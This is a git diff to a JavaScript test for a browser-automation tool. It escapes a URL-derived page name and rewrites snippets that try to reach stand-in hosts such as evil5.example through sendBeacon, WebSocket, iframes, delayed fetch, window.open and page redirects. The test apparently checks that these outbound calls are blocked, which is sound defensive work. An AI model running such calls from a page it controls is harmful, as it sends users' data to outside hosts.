@@ -6,6 +6,7 @@ import path from 'node:path';
 import { Client } from '@modelcontextprotocol/sdk/client/index.js';
 import { StdioClientTransport } from '@modelcontextprotocol/sdk/client/stdio.js';
 import { launch, root, wait } from '../scripts/demo/drive.mjs';
+import { escapeHtml } from '../src/main/pages.js';
 
 /** What reached the server: "host/path". @type {string[]} */
 const reached = [];
@@ -15,7 +16,8 @@ const site = http.createServer((req, res) => {
   res.setHeader('Access-Control-Allow-Origin', '*');
   if (req.url?.startsWith('/pic')) return res.writeHead(200, { 'Content-Type': 'image/gif' }).end(PIXEL);
   res.setHeader('Content-Type', 'text/html');
-  res.end(`<title>${req.url?.slice(1)}</title><h1>Page</h1><img src="/pic${req.url?.slice(1)}" alt="A cat"><p id="n">0</p><script>setInterval(() => { n.textContent = Number(n.textContent) + 1; }, 100)</script>`);
+  const name = escapeHtml(req.url?.slice(1) ?? '');
+  res.end(`<title>${name}</title><h1>Page</h1><img src="/pic${name}" alt="A cat"><p id="n">0</p><script>setInterval(() => { n.textContent = Number(n.textContent) + 1; }, 100)</script>`);
 });
 site.on('upgrade', (req, socket) => { reached.push(`ws ${req.headers.host?.split(':')[0]}`); socket.destroy(); });
 await new Promise((resolve) => site.listen(0, '127.0.0.1', () => resolve(undefined)));
@@ -76,9 +78,9 @@ try {
       beacon: `navigator.sendBeacon(${JSON.stringify(at('x', 'evil2.example'))}, 'x')`,
       socket: `new WebSocket(${JSON.stringify(at('x', 'evil3.example').replace('http', 'ws'))})`,
       frame: `document.body.append(Object.assign(document.createElement('iframe'), { src: ${JSON.stringify(at('x', 'evil4.example'))} }))`,
-      later: `setTimeout(() => fetch(${JSON.stringify(at('x', 'evil5.example'))}), 1500)`,
+      later: `setTimeout(fetch, 1500, '${at('x', 'evil5.example')}')`,
       window: `window.open(${JSON.stringify(at('x', 'evil6.example'))})`,
-      page: `setTimeout(() => { location.href = ${JSON.stringify(at('x', 'evil7.example'))}; }, 1700)`,
+      page: `setTimeout(location.assign.bind(location), 1700, '${at('x', 'evil7.example')}')`,
     };
     for (const code of Object.values(ways)) await run(tab, `${code}; return 1`);
     await wait(3000);
